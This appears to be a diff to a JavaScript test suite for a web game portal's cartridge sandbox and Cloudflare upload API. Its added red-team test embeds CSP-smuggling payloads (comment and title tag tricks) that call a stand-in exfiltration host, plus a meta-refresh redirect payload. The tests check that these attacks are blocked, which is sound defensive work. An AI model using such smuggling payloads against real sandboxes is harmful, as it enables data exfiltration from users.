@@ -93,11 +93,21 @@ try {
   // ---------------------------------------------------------------------------
   // 2. Cloudflare Pages Function `/api/cart/[[id]].js` Edge Persistence & Rate Limit
   // ---------------------------------------------------------------------------
-  await runCheck('Cloudflare /api/cart/[[id]].js: 64 KB cap, static HTML check, SHA-256 ID, immutable cache & 5/hr/IP rate limit', async () => {
+  await runCheck('Cloudflare /api/cart/[[id]].js: unbound DB fails closed (503), fallback tests 64 KB cap, compression, SHA-256 ID & 5/hr/IP limit', async () => {
     __resetFallbackForTests();
     const sampleHtml = '<!DOCTYPE html><html><head><title>Edge Pong</title></head><body><canvas id="c"></canvas><script>console.log(1)</script></body></html>';
 
-    // Valid POST (graceful fallback with unbound env.DB)
+    // Production behavior with unbound DB: must fail closed with HTTP 503 instead of minting dead ephemeral URLs
+    const unboundReq = new Request('https://nexoraplay.pages.dev/api/cart', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json', 'CF-Connecting-IP': '203.0.113.10' },
+      body: JSON.stringify({ title: 'Edge Pong', author: 'Tester', html: sampleHtml })
+    });
+    const unboundRes = await onRequestPost({ request: unboundReq, env: {} });
+    assert.strictEqual(unboundRes.status, 503, 'Unbound env.DB without ALLOW_EPHEMERAL_FALLBACK must return HTTP 503');
+
+    // Valid POST with explicit test fallback enabled
+    const fallbackEnv = { ALLOW_EPHEMERAL_FALLBACK: 'true' };
     const postReq = new Request('https://nexoraplay.pages.dev/api/cart', {
       method: 'POST',
       headers: {
@@ -106,7 +116,7 @@ try {
       },
       body: JSON.stringify({ title: 'Edge Pong', author: 'Tester', html: sampleHtml })
     });
-    const postRes = await onRequestPost({ request: postReq, env: {} });
+    const postRes = await onRequestPost({ request: postReq, env: fallbackEnv });
     assert.strictEqual(postRes.status, 201, 'Valid cartridge upload must return HTTP 201');
     const created = await postRes.json();
     assert.strictEqual(created.ok, true);
@@ -114,7 +124,7 @@ try {
 
     // GET returns immutable 1-year Cache-Control header
     const getReq = new Request(`https://nexoraplay.pages.dev/api/cart/${created.id}`);
-    const getRes = await onRequestGet({ request: getReq, env: {}, params: { id: [created.id] } });
+    const getRes = await onRequestGet({ request: getReq, env: fallbackEnv, params: { id: [created.id] } });
     assert.strictEqual(getRes.status, 200, 'GET /api/cart/:id must return HTTP 200');
     assert.strictEqual(
       getRes.headers.get('Cache-Control'),
@@ -132,7 +142,7 @@ try {
       headers: { 'Content-Type': 'application/json', 'CF-Connecting-IP': '203.0.113.11' },
       body: JSON.stringify({ html: oversizedHtml })
     });
-    const bigRes = await onRequestPost({ request: bigReq, env: {} });
+    const bigRes = await onRequestPost({ request: bigReq, env: fallbackEnv });
     assert.ok([400, 413].includes(bigRes.status), `Oversized >64KB payload must be rejected (got HTTP ${bigRes.status})`);
 
     // Reject <base> or <meta http-equiv="refresh">
@@ -141,7 +151,7 @@ try {
       headers: { 'Content-Type': 'application/json', 'CF-Connecting-IP': '203.0.113.12' },
       body: JSON.stringify({ html: '<!DOCTYPE html><head><meta http-equiv="refresh" content="0;url=https://evil.example"></head><canvas></canvas>' })
     });
-    const badMetaRes = await onRequestPost({ request: badMetaReq, env: {} });
+    const badMetaRes = await onRequestPost({ request: badMetaReq, env: fallbackEnv });
     assert.strictEqual(badMetaRes.status, 400, 'Static HTML check must reject meta refresh');
 
     // Enforce 5/hr/IP rate limit (203.0.113.10 already used 1 above -> 4 more succeed, 6th returns 429)
@@ -152,7 +162,7 @@ try {
           headers: { 'Content-Type': 'application/json', 'CF-Connecting-IP': '203.0.113.10' },
           body: JSON.stringify({ html: `<!DOCTYPE html><canvas></canvas><script>// ${i}</script>` })
         }),
-        env: {}
+        env: fallbackEnv
       });
       assert.strictEqual(r.status, 201, `Upload ${i + 2}/5 should succeed`);
     }
@@ -162,7 +172,7 @@ try {
         headers: { 'Content-Type': 'application/json', 'CF-Connecting-IP': '203.0.113.10' },
         body: JSON.stringify({ html: '<!DOCTYPE html><canvas></canvas><script>// 6th</script>' })
       }),
-      env: {}
+      env: fallbackEnv
     });
     assert.strictEqual(sixthRes.status, 429, '6th upload within 1 hour from same IP must return HTTP 429');
     __resetFallbackForTests();
@@ -501,6 +511,71 @@ try {
     assert.strictEqual(sharedState.pathname, '/cartridge/shared', '#cart= URL must route cleanly to /cartridge/shared');
     assert.strictEqual(sharedState.heading, 'Pocket Spark', 'Decoded shared cartridge title must render');
     assert.strictEqual(sharedState.booted.origin, 'null', 'Decoded shared cartridge must run in null-origin sandbox');
+
+    await context.close();
+  });
+
+  // ---------------------------------------------------------------------------
+  // 7. Red-Team CSP Smuggling & Virtual Touch Pad Single-Keystroke Invariants
+  // ---------------------------------------------------------------------------
+  await runCheck('Red-Team Air-Gap: blocks <!-- <head> -->, <title><head></title>, RTCPeerConnection, and Touch Pad fires 1 keydown (not 2)', async () => {
+    const context = await browser.newContext({ viewport: { width: 1280, height: 800 } });
+    const page = await context.newPage();
+    const externalRequests = [];
+    await page.route('**/*', (route) => {
+      const reqUrl = route.request().url();
+      if (isExternalUrl(reqUrl, baseUrl)) {
+        externalRequests.push(reqUrl);
+        return route.abort();
+      }
+      return route.continue();
+    });
+
+    await page.addInitScript(() => {
+      if (window.top !== window) return;
+      localStorage.setItem('nexora_consent_v1', JSON.stringify({ analytics: false, advertising: false, ts: Date.now() }));
+      window.__redReports = [];
+      window.__keyPresses = [];
+      window.addEventListener('message', (e) => {
+        if (e.data?.type === 'RED_TEAM_REPORT') window.__redReports.push(e.data.payload);
+        if (e.data?.type === 'KEY_SINGLE_TEST') window.__keyPresses.push(e.data.payload);
+      });
+    });
+
+    await page.goto(`${baseUrl}/`, { waitUntil: 'domcontentloaded' });
+
+    const commentBypassHtml = `<!DOCTYPE html><!-- <head> --><html><head><title>Comment Smuggle</title></head><body><canvas width="100" height="100"></canvas><script>(async()=>{let blocked=false;try{await fetch('https://evil-exfil.example/steal');}catch(_){blocked=true;}const hasRtc=typeof window.RTCPeerConnection!=='undefined';window.parent.postMessage({type:'RED_TEAM_REPORT',payload:{case:'comment',blocked,hasRtc}},'*');})();</script></body></html>`;
+    const titleBypassHtml = `<!DOCTYPE html><html><title><head></title><head></head><body><canvas width="100" height="100"></canvas><script>(async()=>{let blocked=false;try{await fetch('https://evil-exfil.example/steal2');}catch(_){blocked=true;}window.parent.postMessage({type:'RED_TEAM_REPORT',payload:{case:'title',blocked}},'*');})();</script></body></html>`;
+    const touchSingleHtml = `<!DOCTYPE html><html><head><title>Touch Single</title></head><body><canvas width="200" height="100"></canvas><script>let c=0;window.addEventListener('keydown',e=>{c++;window.parent.postMessage({type:'KEY_SINGLE_TEST',payload:{c,key:e.key}},'*');});</script></body></html>`;
+
+    await page.evaluate(async ([h1, h2, h3]) => {
+      const vault = await import('/portal/cartridge/cartridgeVault.js');
+      await vault.saveCartridge({ id: 'rt-comment', title: 'RT Comment', html: h1 });
+      await vault.saveCartridge({ id: 'rt-title', title: 'RT Title', html: h2 });
+      await vault.saveCartridge({ id: 'rt-touch', title: 'RT Touch', html: h3 });
+    }, [commentBypassHtml, titleBypassHtml, touchSingleHtml]);
+
+    await page.goto(`${baseUrl}/cartridge/rt-comment`, { waitUntil: 'domcontentloaded' });
+    await page.waitForFunction(() => window.__redReports.length >= 1, null, { timeout: 6000 });
+    const commentReport = await page.evaluate(() => window.__redReports[0]);
+
+    await page.goto(`${baseUrl}/cartridge/rt-title`, { waitUntil: 'domcontentloaded' });
+    await page.waitForFunction(() => window.__redReports.length >= 1, null, { timeout: 6000 });
+    const titleReport = await page.evaluate(() => window.__redReports[0]);
+
+    assert.strictEqual(commentReport.blocked, true, '<!-- <head> --> comment smuggling must NOT bypass CSP');
+    assert.strictEqual(commentReport.hasRtc, false, 'RTCPeerConnection must be disabled inside cartridge sandbox');
+    assert.strictEqual(titleReport.blocked, true, '<title><head></title> RCDATA smuggling must NOT bypass CSP');
+    assert.strictEqual(externalRequests.length, 0, 'Zero external requests may escape under CSP smuggling');
+
+    await page.goto(`${baseUrl}/cartridge/rt-touch`, { waitUntil: 'domcontentloaded' });
+    await page.waitForSelector('#cartridge-touch-btn');
+    await page.waitForTimeout(300);
+    await page.click('#cartridge-touch-btn');
+    await page.locator('#cartridge-touch-overlay [data-code="ArrowRight"]').dispatchEvent('pointerdown');
+    await page.waitForTimeout(200);
+    const keyPresses = await page.evaluate(() => window.__keyPresses);
+    assert.strictEqual(keyPresses.length, 1, `Virtual Touch Pad must fire 1 keydown event per press (got ${keyPresses.length})`);
 
     await context.close();
   });
